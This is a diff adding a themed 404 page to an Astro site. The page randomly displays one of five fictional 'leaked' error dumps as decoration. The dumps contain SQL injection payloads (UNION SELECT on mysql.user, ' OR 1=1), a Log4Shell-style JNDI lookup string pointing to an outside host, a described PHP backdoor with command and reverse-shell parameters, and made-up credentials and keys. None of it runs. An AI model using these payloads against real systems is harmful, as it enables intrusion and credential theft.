@@ -1,0 +1,229 @@
+---
+import Layout from '~/layouts/Layout.astro'
+
+type Line = { t?: string; k?: string; v?: string; c?: 'err' | 'ok' | 'leak' | 'rule' | 'dim' }
+type Dump = { lines: Line[] }
+
+const TONE: Record<string, string> = {
+  err: 'text-red-500',
+  ok: 'text-green-500',
+  leak: 'text-amber-500',
+  rule: 'text-blue-500/70',
+  dim: 'text-muted-foreground/50',
+}
+
+const DUMPS: Dump[] = [
+
+  {
+    lines: [
+      { t: '[2025-11-04 03:17:22] api.ERROR: JsonWebTokenError: invalid signature', c: 'err' },
+      { t: '    at verify (/srv/www/api/node_modules/jsonwebtoken/verify.js:171:19)', c: 'dim' },
+      { t: '    at getSecret (/srv/www/api/src/middleware/auth.js:42:11)', c: 'dim' },
+      { t: '    at Layer.handle_request (/srv/www/api/node_modules/express/lib/router/layer.js:95:5)', c: 'dim' },
+      { t: '' },
+      { t: '── request context dumped (NODE_ENV=development) ──────────────', c: 'rule' },
+      { k: 'jwt.algorithm', v: 'HS256' },
+      { k: 'jwt.secret', v: '"ƒ011øW_th€_wH!7€_RaßBit"', c: 'err' },
+      { k: 'jwt.issuer', v: 'toykoneon.github.io/auth' },
+      { k: 'jwt.expiresIn', v: '90d  (refresh tokens never revoked)' },
+      {
+        k: 'session.token',
+        v: 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiI0MiIsInJvbGUiOiJhZG1pbiJ9.',
+        c: 'leak',
+      },
+      { k: 'mongo.uri', v: 'mongodb://svc_api:m@Tr1X%263@db01.internal:27017/prod?authSource=admin' },
+      { k: 'redis.uri', v: 'redis://:tokyo2@cache02.internal:6379/0' },
+      { k: 'cors.origin', v: '*   (credentials: true)' },
+      { k: 'debug.routes', v: '/api/v2/_debug/env, /api/v2/_debug/exec' },
+      { t: '' },
+      { t: '! alg is not validated server-side — "alg":"none" accepted since v2.1.0', c: 'dim' },
+    ],
+  },
+
+  {
+    lines: [
+      { t: 'GET /gh-content/uploads/2025/thumb.php → 200 OK  (shell handler registered)', c: 'ok' },
+      { t: '' },
+      { t: '── mod_backdoor/1.4 route table ───────────────────────────────', c: 'rule' },
+      { k: 'GET  /backdoor?cmd=<sh>', v: "passthru($_GET['cmd'])  — no auth, no allowlist" },
+      { k: 'GET  /backdoor?cmd=cat+/etc/passwd', v: '200  (response cached 4m ago)', c: 'ok' },
+      { k: 'POST /backdoor/upload', v: 'move_uploaded_file() — extension filter disabled' },
+      { k: 'GET  /backdoor?rev=<host>:<port>', v: 'spawns /bin/bash -i, inherits www-data' },
+      { t: '' },
+      { t: '── cached response: /backdoor?cmd=cat+/etc/passwd ─────────────', c: 'rule' },
+      { t: 'root:x:0:0:root:/root:/bin/zsh', c: 'leak' },
+      { t: 'www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin', c: 'leak' },
+      { t: 'mysql:x:107:112:MySQL Server,,,:/nonexistent:/bin/false', c: 'leak' },
+      { t: 'deploy:x:1000:1000:deploy,,,:/home/deploy:/bin/bash', c: 'leak' },
+      { t: 'tokyoneon:x:1001:1001::/home/tokyoneon:/bin/zsh', c: 'leak' },
+      { t: '' },
+      { t: '# runtime uid=33(www-data) gid=33(www-data)', c: 'dim' },
+      { t: '# sudoers: www-data ALL=(ALL) NOPASSWD: /usr/bin/systemctl, /usr/bin/find', c: 'err' },
+    ],
+  },
+
+  {
+    lines: [
+      { t: 'phpinfo()  —  PHP Version 5.6.40   (EOL 2019-01-10, unpatched)', c: 'err' },
+      { t: '' },
+      { t: '── Configuration ─────────────────────────────────────────────', c: 'rule' },
+      { k: 'System', v: 'Linux web01.internal 4.19.0-21-amd64 x86_64' },
+      { k: 'Server API', v: 'Apache 2.0 Handler   (mod_php, running as www-data)' },
+      { k: 'Loaded Configuration', v: '/etc/php/5.6/apache2/php.ini' },
+      { k: 'Additional .ini', v: '20-xdebug.ini  → xdebug.remote_enable=1, remote_connect_back=1', c: 'leak' },
+      { k: 'DOCUMENT_ROOT', v: '/var/www/html' },
+      { k: 'allow_url_include', v: 'On            expose_php          On', c: 'leak' },
+      { k: 'allow_url_fopen', v: 'On            register_globals    On', c: 'leak' },
+      { k: 'display_errors', v: 'On            disable_functions   (no value)', c: 'leak' },
+      { k: 'open_basedir', v: '(no value)    magic_quotes_gpc    Off' },
+      { k: 'session.save_path', v: '/var/lib/php/sessions   (mode 0777)', c: 'leak' },
+      { k: 'upload_tmp_dir', v: '/var/www/html/tmp       (web-reachable)', c: 'leak' },
+      { k: 'mysqli / pdo_mysql', v: 'enabled → localhost:3306  root / (empty password)', c: 'leak' },
+      { k: 'HTTP_X_FORWARDED_FOR', v: '185.199.108.153, 185.199.110.153' },
+      { k: 'SERVER_SIGNATURE', v: 'Apache/2.4.25 (Debian) OpenSSL/1.0.2u PHP/5.6.40' },
+    ],
+  },
+
+  {
+    lines: [
+      { t: 'PHP Fatal error:  Uncaught mysqli_sql_exception:', c: 'err' },
+      { t: '  You have an error in your SQL syntax; check the manual that corresponds', c: 'err' },
+      { t: "  to your MariaDB server version for the right syntax to use near ''' UNION", c: 'err' },
+      { t: '  SELECT 1,concat(user,0x3a,authentication_string),3 FROM mysql.user-- -' + "'", c: 'err' },
+      { t: '  at line 1', c: 'err' },
+      { t: '' },
+      { t: '── statement ─────────────────────────────────────────────────', c: 'rule' },
+      { k: 'query', v: "SELECT id,title,body FROM wp_posts WHERE post_title LIKE '%' OR 1=1-- -%'", c: 'leak' },
+      { k: 'params', v: "q => \"' OR 1=1-- -\"   (interpolated, not bound)", c: 'err' },
+      { k: 'thrown in', v: '/var/www/html/gh-content/themes/legacy/search.php:88' },
+      { k: 'stack', v: 'mysqli_query() ← db_query() ← render_search() ← template_include()', c: 'dim' },
+      { t: '' },
+      { t: '── connection ────────────────────────────────────────────────', c: 'rule' },
+      { k: 'dsn', v: 'mysql:host=127.0.0.1;port=3306;dbname=wp_prod' },
+      { k: 'user', v: "root@localhost / 'Passw0rd2025!'", c: 'leak' },
+      { k: 'grants', v: 'GRANT ALL PRIVILEGES ON *.* WITH GRANT OPTION  (incl. FILE)', c: 'leak' },
+      { k: 'secure_file_priv', v: "''   → SELECT ... INTO OUTFILE /var/www/html/*.php", c: 'leak' },
+    ],
+  },
+
+  {
+    lines: [
+      { t: 'Whitelabel Error Page — 500  ·  management.endpoints.web.exposure.include=*', c: 'err' },
+      { t: 'org.springframework.expression.spel.SpelEvaluationException: EL1008E', c: 'err' },
+      { t: '    at o.s.b.a.web.ErrorMvcAutoConfiguration$StaticView.render(:107)', c: 'dim' },
+      { t: '' },
+      { t: '── applicationConfig: [classpath:/application-prod.yml] ───────', c: 'rule' },
+      { k: 'spring.datasource.url', v: 'jdbc:postgresql://db.internal:5432/orders', c: 'dim' },
+      { k: 'spring.datasource.username', v: 'postgres', c: 'dim' },
+      { k: 'spring.datasource.password', v: '$€creT_P0stgr3s-2025!  (VAULT lookup missed, fell back to literal)', c: 'err' },
+      { k: 'cloud.aws.credentials.accessKey', v: 'ZRVSBFYOMQBUQOXMVHNUDZQIORRCPPNI', c: 'dim' },
+      { k: 'cloud.aws.credentials.secretKey', v: 'wqfCtVAzcj0kM0NyRXRfa+KCrMKlCg', c: 'err' },
+      { k: 'cloud.aws.s3.bucket', v: 'tokyo-prod  (ACL: public-read-write)', c: 'dim' },
+      { k: 'jwt.signing-key', v: 'HS256:ZsO4wqPCozBXLXRo4oKsX1doISvigqwtUmHDn2IhdAo', c: 'dim' },
+      { k: 'logging.pattern.level', v: '%X{userId} ${jndi:ldap://198.51.100.9/a}', c: 'dim' },
+      { k: 'server.tomcat.basedir', v: '/opt/app/tmp   (world-writable, process uid=0)', c: 'dim' },
+      { t: '' },
+      { t: '! writable sinks: POST /actuator/env, /actuator/restart, /actuator/gateway/routes', c: 'dim' },
+    ],
+  },
+]
+
+const pad = (lines: Line[]) => Math.max(0, ...lines.map((l) => (l.k ? l.k.length : 0))) + 2
+
+const HOME_DELAY = '0.5'
+---
+
+<Layout title="Page Not Found" description="404 Page">
+  <div class="not-found flex-1 flex justify-center font-mono" data-pagefind-ignore>
+    <div class="relative z-[1] w-full global-layout-width py-12 px-8 text-sm">
+      {
+        DUMPS.map((dump) => (
+          <div data-err hidden class="animate-fade-in mb-6 overflow-x-auto" style="animation-delay: 0.15s">
+            <div class="ml-6 border-l border-red-500/30 pl-4 leading-relaxed">
+              {dump.lines.map((l) => (
+                <div class="whitespace-pre">
+                  {l.k !== undefined ? (
+                    <>
+                      <span class="text-muted-foreground/50">{l.k.padEnd(pad(dump.lines))}</span>
+                      <span class={TONE[l.c ?? ''] ?? 'text-muted-foreground'}>{l.v}</span>
+                    </>
+                  ) : (
+                    <span class={TONE[l.c ?? ''] ?? 'text-muted-foreground'}>{l.t || ' '}</span>
+                  )}
+                </div>
+              ))}
+            </div>
+          </div>
+        ))
+      }
+
+      <script is:inline>
+        ;(function () {
+          var blocks = document.querySelectorAll('[data-err]')
+          if (blocks.length) blocks[Math.floor(Math.random() * blocks.length)].removeAttribute('hidden')
+        })()
+      </script>
+
+      <div class="flex items-center text-muted-foreground mb-2 animate-fade-in" style={`animation-delay: ${HOME_DELAY}s`}>
+        <span class="text-blue-500 mr-2 w-4 shrink-0 text-center">›</span>
+        <span
+          class="animate-typing cursor-pointer text-muted-foreground/50 hover:text-foreground"
+          style={`animation-delay: ${HOME_DELAY}s`}
+          onclick="window.location.href='/'">exit</span
+        >
+      </div>
+    </div>
+  </div>
+</Layout>
+
+<style>
+  .animate-typing {
+    animation: typing 0.4s cubic-bezier(0.4, 0, 0.2, 1) forwards;
+    overflow: hidden;
+    white-space: nowrap;
+    display: inline-block;
+  }
+
+  @keyframes typing {
+    from {
+      width: 0ch;
+    }
+    to {
+      width: var(--typing-width, 20ch);
+    }
+  }
+
+  @keyframes fadeIn {
+    0% {
+      opacity: 0;
+      transform: translateY(-4px);
+    }
+    100% {
+      opacity: 1;
+      transform: translateY(0);
+    }
+  }
+
+  .animate-fade-in {
+    animation: fadeIn 0.4s cubic-bezier(0.4, 0, 0.2, 1) forwards;
+    opacity: 0;
+    will-change: transform;
+  }
+
+  @media (prefers-reduced-motion: reduce) {
+    .animate-typing,
+    .animate-fade-in {
+      animation-duration: 0.01ms;
+      animation-delay: 0ms !important;
+    }
+  }
+</style>
+
+<script>
+  document.addEventListener('DOMContentLoaded', () => {
+    document.querySelectorAll('.animate-typing').forEach((el) => {
+      const text = el.textContent || ''
+      ;(el as HTMLElement).style.setProperty('--typing-width', `${text.length}ch`)
+    })
+  })
+</script>
